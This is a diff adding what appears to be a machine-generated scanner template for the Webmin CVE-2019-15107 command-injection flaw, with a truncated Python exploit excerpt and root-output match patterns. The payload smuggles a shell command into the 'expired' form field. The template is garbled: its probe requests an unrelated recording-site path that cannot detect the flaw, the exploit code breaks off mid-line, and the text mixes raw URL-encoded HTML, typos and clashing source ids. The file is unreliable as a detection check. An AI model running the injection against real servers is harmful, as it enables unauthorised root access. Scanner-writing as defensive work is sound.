@@ -1,0 +1,136 @@
+Id:
+VulnIde: 'vuln-Tss-5452'
+Name: 'CVE-2019-15107-Webmin &lt;=1.920 password_change.cgi 远程命令执行漏洞'
+CVEId: 'CVE-2019-15107'
+PrivilegeVuln: 0
+Enabled: true
+Level: critical
+RequestConfigs:
+  - Method: GET
+    Url: '/a/YzMmXQyvZcsBF9OzccXxmHmyQ'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      uid=0(root)
+      uid=33(www-data)
+      root:x:0:0
+      root:!:0:0
+      total  
+      <li>total
+      directory listing
+      phpinfo()
+      PHP Version
+      HELLO_RCE
+       System.Runtime
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-78'
+CvssScore: '9.8'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2019-15107-Webmin &lt;=1.920 password_change.cgi 远程命令执行漏洞
+  
+  【复现要点（语料节选）】
+  %3Cp%3E#UTE-2019-15107_webminRCE%3Cbr%3E
+  webnin 1.920的未经授权的RcE漏洞利用%3C/p%3E
+  %3Cp%3E修改版本https://github.com/jas502n/CVE-2019-15107%3Cbr%3E
+  POC%3Cbr%3E
+  %3Ca href="https://asciinema.org/a/YzMmXQyvZcsBF9OzccXxmHmyQ"%3Ehttps://asciinema.org/a/YzMmXQyvZcsBF9OzccXxmHmyQ%3C/a%3E%3C/p%3E
+  %3Cbr%3E%3Cbr%3E%3Cbr%3E
+  # CVE-2019-15107_webminRCE
+  unauthorized RcE exploit for webnin  &lt; 1.920
+  modified version of https://github.com/jas502n/CVE-2019-15107
+  POC
+  https://asciinema.org/a/YzMmXQyvZcsBF9OzccXxmHmyQ
+  import requests
+  import re
+  requests.packages.urllib3.disable_warnings()
+  import sys
+  def exploit(vuln_url, cmd):
+      headers = {
+      'Accept-Encoding': "gzip, deflate",
+      'Accept': "*/*",
+      'Accept-Language': "en",
+      'User-Agent': "Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)",
+      'Connection': "close",
+      'Cookie': "redirect=1; testing=1; sid=x; sessiontest=1",
+      'Referer': sys.argv[1] + "/session_login.cgi",
+      'Content-Type': "application/x-www-form-urlencoded",
+      'Content-Length': "60",
+      'cache-control': "no-cache"
+      } 
+      payload=payload = 'user=gotroot&pam=&expired=2|echo "";{}'.format(cmd)
+      r = requests.post(url=vuln_url, headers=headers, da
+  
+  【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+  【语料来源】xsssql（xsssql/aid-9294）
+Solution: |-
+  禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=109294
+  https://github.com/psw01/CVE-2019-15107_webminRCE
+  https://github.com/jas502n/CVE-2019-15107%3Cbr%3E
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2019-15107-Webmin &lt;=1.920 password_change.cgi 远程命令执行漏洞
+    Description: |
+      【语料描述】CVE-2019-15107-Webmin &lt;=1.920 password_change.cgi 远程命令执行漏洞
+      
+      【复现要点（语料节选）】
+      %3Cp%3E#UTE-2019-15107_webminRCE%3Cbr%3E
+      webnin 1.920的未经授权的RcE漏洞利用%3C/p%3E
+      %3Cp%3E修改版本https://github.com/jas502n/CVE-2019-15107%3Cbr%3E
+      POC%3Cbr%3E
+      %3Ca href="https://asciinema.org/a/YzMmXQyvZcsBF9OzccXxmHmyQ"%3Ehttps://asciinema.org/a/YzMmXQyvZcsBF9OzccXxmHmyQ%3C/a%3E%3C/p%3E
+      %3Cbr%3E%3Cbr%3E%3Cbr%3E
+      # CVE-2019-15107_webminRCE
+      unauthorized RcE exploit for webnin  &lt; 1.920
+      modified version of https://github.com/jas502n/CVE-2019-15107
+      POC
+      https://asciinema.org/a/YzMmXQyvZcsBF9OzccXxmHmyQ
+      import requests
+      import re
+      requests.packages.urllib3.disable_warnings()
+      import sys
+      def exploit(vuln_url, cmd):
+          headers = {
+          'Accept-Encoding': "gzip, deflate",
+          'Accept': "*/*",
+          'Accept-Language': "en",
+          'User-Agent': "Mozilla/5.0 (compatible; MSIE 9.0; Windows NT 6.1; Win64; x64; Trident/5.0)",
+          'Connection': "close",
+          'Cookie': "redirect=1; testing=1; sid=x; sessiontest=1",
+          'Referer': sys.argv[1] + "/session_login.cgi",
+          'Content-Type': "application/x-www-form-urlencoded",
+          'Content-Length': "60",
+          'cache-control': "no-cache"
+          } 
+          payload=payload = 'user=gotroot&pam=&expired=2|echo "";{}'.format(cmd)
+          r = requests.post(url=vuln_url, headers=headers, da
+      
+      【判定依据】payload 执行后响应回显命令输出特征（uid=/root:/phpinfo 等）即判定。
+      【语料来源】xsssql（xsssql/aid-9294）
+    Solution: |
+      禁止将不可信输入传入命令/代码执行函数，使用白名单校验；及时升级受影响组件；限制执行账户权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Remote Code Execution (xsssql aid-9294)
+    Description: |
+      [Corpus] Remote Code Execution in the component described by the article (aid-9294). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Never pass untrusted input to command/code execution functions; validate with allowlists; upgrade affected components promptly; restrict runtime account privileges.
+    AffectedProducts: ""
